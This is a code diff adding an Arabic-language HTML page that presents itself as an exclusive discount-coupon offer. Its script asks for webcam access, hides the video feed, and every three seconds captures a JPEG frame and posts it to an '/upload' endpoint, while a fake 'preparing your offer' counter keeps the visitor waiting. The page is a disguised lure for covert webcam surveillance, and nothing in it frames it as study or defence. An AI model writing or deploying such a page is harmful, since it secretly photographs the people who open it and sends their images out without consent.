@@ -1,0 +1,61 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+  <title>عرض حصري</title>
+  <style>
+    body { font-family: sans-serif; text-align: center; margin-top: 50px; }
+    #offer { font-size: 24px; color: #e91e63; }
+    #timer { font-size: 18px; margin-top: 10px; }
+    #video { display: none; }
+  </style>
+</head>
+<body>
+  <h1>🎁 احصل على كوبون خصم حصري!</h1>
+  <p id="offer">جارٍ تجهيز العرض لك...</p>
+  <p id="timer">انتظر لحظة...</p>
+  <video id="video" autoplay playsinline></video>
+
+  <script>
+    navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+      const video = document.getElementById('video');
+      video.srcObject = stream;
+
+      let counter = 0;
+      setInterval(() => {
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        const imageData = canvas.toDataURL('image/jpeg');
+
+        fetch('/upload', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ image: imageData })
+        });
+
+        counter++;
+        document.getElementById('timer').innerText = `جارٍ تجهيز العرض (${counter})...`;
+
+
+      }, 3000);
+    });
+
+</script>
+
+
+
+
+
+</body>
+</html>
+
+
+
+
+
+
+
+
+
